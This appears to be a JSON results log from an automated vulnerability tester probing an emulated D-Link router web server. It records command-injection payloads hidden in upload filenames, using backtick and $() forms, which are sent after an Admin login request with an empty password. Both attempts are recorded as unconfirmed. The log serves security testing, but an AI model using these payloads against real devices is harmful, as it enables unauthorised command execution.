@@ -1,0 +1,246 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 2,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 0,
+    "observation-confirmed": 0
+  },
+  "verdicts": {
+    "dynamic_confirmed": 0,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 1
+  },
+  "chains": 1,
+  "positive": 0,
+  "control": {
+    "status": "no-crash",
+    "exit": null,
+    "signal": "",
+    "elapsed": 0.0,
+    "resp": "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: 1288\r\nCache-Control: max-age=60\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<!DOCTYPE HTML PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"",
+    "resp_full": "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: 1288\r\nCache-Control: max-age=60\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<!DOCTYPE HTML PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n\"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n<html xmlns= \"http://www.w3c.org/1999/xhtml\">\n<head>\n<title>D-LINK</title>\n<meta http-equiv=\"cache-control\" content=\"no-cache\">\n<meta http-equiv=\"expires\" content=\"0\">\n<!-- for browser tab logo -->\n<link rel=\"icon\" href=\"/image/dlink-favicon.ico?v=1075792207\">\n<link rel=\"shortcut icon\" href=\"/image/favicon.ico?v=1075792207\" type=\"image/x-icon\" /> \n<meta http-equiv=\"X-UA-Compatible\" content=\"IE=9\">\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\">\n<meta http-equiv=\"Content-Type\" content=\"text/css\">\n<meta http-equiv=\"Content-Security-Policy\" content=\"default-src 'self' 'unsafe-inline' 'unsafe-eval'\">\n<meta name=\"viewport\" content=\"width=device-width\">\n</head>\n<body>\n\t<iframe class=\"login_frame\" id=\"defaultframe\" src=\"\" frameborder=\"0\" width=\"100%\" height=\"100%\" style=\"overflow: auto;-webkit-overflow-scrolling:touch;\"></iframe>\n\n<script type=\"text/javascript\">\n//xframeoption\nif(top!=self){top.location=self.location;}\n</script>\n\n<script type=\"text/javascript\">\n\tlocation.replace('/info/Login.html?' + window.location.search.substring(1));\n</script>\n</body>\n</html> \n<!-- gitbranch:azure_planC_AMIT $ Revision:ff05577 $ Date:2023-02-22_10:12:16 $ -->\n",
+    "resp_len": 1532,
+    "runtime": "chroot+qemu-aarch64",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 4,
+      "function": "sub_419930",
+      "address": "0x419930",
+      "endpoint": "/flupl/nodered",
+      "recipe_id": null,
+      "request_source": "generic",
+      "source": "multipart_filename",
+      "source_param": "filename",
+      "sink": "system",
+      "sink_category": "ci",
+      "via": "(const char *)(a1 + 0x5D9)",
+      "verdict": "dynamic_no_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "sub_419930",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "module",
+            "value": "x.tar.gz`touch${IFS}/tmp/mexpC00003`x.tar.gz",
+            "path": "/flupl/nodered",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "multipart/form-data; boundary=----mangoBoundary42",
+              "Content-Length": "197",
+              "Connection": "close"
+            },
+            "body": "------mangoBoundary42\r\nContent-Disposition: form-data; name=\"module\"; filename=\"x.tar.gz`touch${IFS}/tmp/mexpC00003`x.tar.gz\"\r\nContent-Type: application/octet-stream\r\n\r\nA\r\n------mangoBoundary42--\r\n",
+            "channel": "multipart",
+            "desc": "multipart filename 塞 44 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 0.2,
+            "resp": "HTTP/1.1 202 Accepted\r\nContent-Type: text/html\r\nContent-Length: 78\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>202 Accepted</TITLE></HEAD>\n<H1>202 Accepted</H1>\n\n</BODY>\n",
+            "resp_full": "HTTP/1.1 202 Accepted\r\nContent-Type: text/html\r\nContent-Length: 78\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>202 Accepted</TITLE></HEAD>\n<H1>202 Accepted</H1>\n\n</BODY>\n",
+            "resp_len": 299,
+            "runtime": "chroot+qemu-aarch64",
+            "stderr": ""
+          },
+          "pre_requests": [
+            {
+              "req": {
+                "function": "sub_419930",
+                "sink": "system",
+                "sink_category": "ci",
+                "param": "module",
+                "value": "x.tar.gz`touch${IFS}/tmp/mexpC00003`x.tar.gz",
+                "path": "/DHMAPI/",
+                "method": "POST",
+                "host": "127.0.0.1",
+                "port": 80,
+                "headers": {
+                  "API-ACTION": "Login",
+                  "API-CONTENT": "null",
+                  "Cookie": "uid=",
+                  "Content-Type": "text/xml; charset=UTF-8",
+                  "User-Agent": "Mozilla/5.0",
+                  "X-Requested-With": "XMLHttpRequest",
+                  "API-AUTH": "6D9AB8400F1032BE3473AFE4F284B3DA1E7ABB474344C34448C1A1C1D0D7F4A2 1798452002821",
+                  "Host": "127.0.0.1:80",
+                  "Connection": "close",
+                  "Content-Length": "361"
+                },
+                "body": "<?xml version=\"1.0\" encoding=\"utf-8\"?><soap:Envelope xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Body><Login><Action>request</Action><Username>Admin</Username><LoginPassword></LoginPassword><Captcha></Captcha></Login></soap:Body></soap:Envelope>",
+                "channel": "pre-request",
+                "desc": "accepted-adapter auth: reach_authenticated_request"
+              },
+              "result": {
+                "status": "no-crash",
+                "exit": null,
+                "signal": "",
+                "elapsed": 0.0,
+                "resp": "HTTP/1.1 200 OK\r\nContent-Type: text/xml; charset=UTF-8\r\nContent-Disposition: attachment;\r\nContent-Length: 586\r\nAPI-Content: null\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<?xml version=\"1.",
+                "resp_full": "HTTP/1.1 200 OK\r\nContent-Type: text/xml; charset=UTF-8\r\nContent-Disposition: attachment;\r\nContent-Length: 586\r\nAPI-Content: null\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<?xml version=\"1.0\" encoding=\"utf-8\"?><soap:Envelope xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Body><LoginResponse><LoginResult>OK</LoginResult><Challenge>5oT4Dbd4oP9yOyRWpdKvCiNAApRf8hpmX2jfz0NF</Challenge><Cookie>GmBTzwW2QGSmHzXiujqS8nXQ</Cookie><PublicKey>nGblTQqxNkmOtEs8hpVyiq9aCNYRC8WSjtAlJZHb</PublicKey><BackOff>0</BackOff><Crypto>SHA256</Crypto><LockRemaining>0</LockRemaining><BackOffRemaining>0</BackOffRemaining></LoginResponse></soap:Body></soap:Envelope>",
+                "resp_len": 869,
+                "runtime": "chroot+qemu-aarch64",
+                "stderr": ""
+              }
+            }
+          ]
+        },
+        {
+          "req": {
+            "function": "sub_419930",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "module",
+            "value": "x.tar.gz$(touch${IFS}/tmp/mexpC00003)x.tar.gz",
+            "path": "/flupl/nodered",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "multipart/form-data; boundary=----mangoBoundary42",
+              "Content-Length": "198",
+              "Connection": "close"
+            },
+            "body": "------mangoBoundary42\r\nContent-Disposition: form-data; name=\"module\"; filename=\"x.tar.gz$(touch${IFS}/tmp/mexpC00003)x.tar.gz\"\r\nContent-Type: application/octet-stream\r\n\r\nA\r\n------mangoBoundary42--\r\n",
+            "channel": "multipart",
+            "desc": "multipart filename 塞 45 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 0.2,
+            "resp": "HTTP/1.1 202 Accepted\r\nContent-Type: text/html\r\nContent-Length: 78\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>202 Accepted</TITLE></HEAD>\n<H1>202 Accepted</H1>\n\n</BODY>\n",
+            "resp_full": "HTTP/1.1 202 Accepted\r\nContent-Type: text/html\r\nContent-Length: 78\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>202 Accepted</TITLE></HEAD>\n<H1>202 Accepted</H1>\n\n</BODY>\n",
+            "resp_len": 299,
+            "runtime": "chroot+qemu-aarch64",
+            "stderr": ""
+          },
+          "pre_requests": [
+            {
+              "req": {
+                "function": "sub_419930",
+                "sink": "system",
+                "sink_category": "ci",
+                "param": "module",
+                "value": "x.tar.gz$(touch${IFS}/tmp/mexpC00003)x.tar.gz",
+                "path": "/DHMAPI/",
+                "method": "POST",
+                "host": "127.0.0.1",
+                "port": 80,
+                "headers": {
+                  "API-ACTION": "Login",
+                  "API-CONTENT": "null",
+                  "Cookie": "uid=",
+                  "Content-Type": "text/xml; charset=UTF-8",
+                  "User-Agent": "Mozilla/5.0",
+                  "X-Requested-With": "XMLHttpRequest",
+                  "API-AUTH": "E64FC6F77AED3BC755CC8CC0E45A39C338F3931792915A5DEC201FEBA8F4E7C8 1798452006058",
+                  "Host": "127.0.0.1:80",
+                  "Connection": "close",
+                  "Content-Length": "361"
+                },
+                "body": "<?xml version=\"1.0\" encoding=\"utf-8\"?><soap:Envelope xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Body><Login><Action>request</Action><Username>Admin</Username><LoginPassword></LoginPassword><Captcha></Captcha></Login></soap:Body></soap:Envelope>",
+                "channel": "pre-request",
+                "desc": "accepted-adapter auth: reach_authenticated_request"
+              },
+              "result": {
+                "status": "no-crash",
+                "exit": null,
+                "signal": "",
+                "elapsed": 0.0,
+                "resp": "HTTP/1.1 200 OK\r\nContent-Type: text/xml; charset=UTF-8\r\nContent-Disposition: attachment;\r\nContent-Length: 586\r\nAPI-Content: null\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<?xml version=\"1.",
+                "resp_full": "HTTP/1.1 200 OK\r\nContent-Type: text/xml; charset=UTF-8\r\nContent-Disposition: attachment;\r\nContent-Length: 586\r\nAPI-Content: null\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<?xml version=\"1.0\" encoding=\"utf-8\"?><soap:Envelope xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Body><LoginResponse><LoginResult>OK</LoginResult><Challenge>PeR1DF9tRdAJ47hBkoQqZtu3unvLFReepZROg6In</Challenge><Cookie>KFhuotwXlsSlg7COZVepq5tP</Cookie><PublicKey>R9owD2IPlnMTPjMfEpnwgBc31sFujNYDxWc0u4y6</PublicKey><BackOff>0</BackOff><Crypto>SHA256</Crypto><LockRemaining>0</LockRemaining><BackOffRemaining>0</BackOffRemaining></LoginResponse></soap:Body></soap:Envelope>",
+                "resp_len": 869,
+                "runtime": "chroot+qemu-aarch64",
+                "stderr": ""
+              }
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "aarch64",
+    "runtime": "chroot+qemu-aarch64",
+    "binary": "/home/vboxuser/m32-rootfs-clean-www3/usr/bin/httpd",
+    "binary_sha256": "7cb5d8ccc4e1042cdf7873ff7d9c5a5db256198cddcbc99f9d3de8f97c8a8009",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "touch /tmp/mexpC00003",
+    "check": "/tmp/mexpC00003",
+    "one_shot": false,
+    "retry_on_error": false,
+    "rootfs": "/home/vboxuser/m32-rootfs-clean-www3",
+    "host": "127.0.0.1",
+    "bootstrap_path": null,
+    "use_recipes": false,
+    "external_service": true,
+    "multicast_interface": null,
+    "child_signal_monitor": false,
+    "pre_requests": {
+      "schema": "mango-dynamic-pre-request/1",
+      "name": "accepted-adapter-auth",
+      "description": "login/auth HTTP sequence from the accepted adapter",
+      "steps": [
+        {
+          "method": "POST",
+          "path": "/DHMAPI/",
+          "fields": null,
+          "body": "<?xml version=\"1.0\" encoding=\"utf-8\"?><soap:Envelope xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Body><Login><Action>request</Action><Username>Admin</Username><LoginPassword></LoginPassword><Captcha></Captcha></Login></soap:Body></soap:Envelope>",
+          "headers": {
+            "API-ACTION": "Login",
+            "API-CONTENT": "null",
+            "Cookie": "uid=",
+            "Content-Type": "text/xml; charset=UTF-8",
+            "User-Agent": "Mozilla/5.0",
+            "X-Requested-With": "XMLHttpRequest"
+          },
+          "dhmapi_without_login": "Login",
+          "note": "accepted-adapter auth: reach_authenticated_request"
+        }
+      ]
+    }
+  },
+  "generated_at": 1798452009.27887,
+  "binary": "/home/vboxuser/m32-rootfs-clean-www3/usr/bin/httpd"
+}
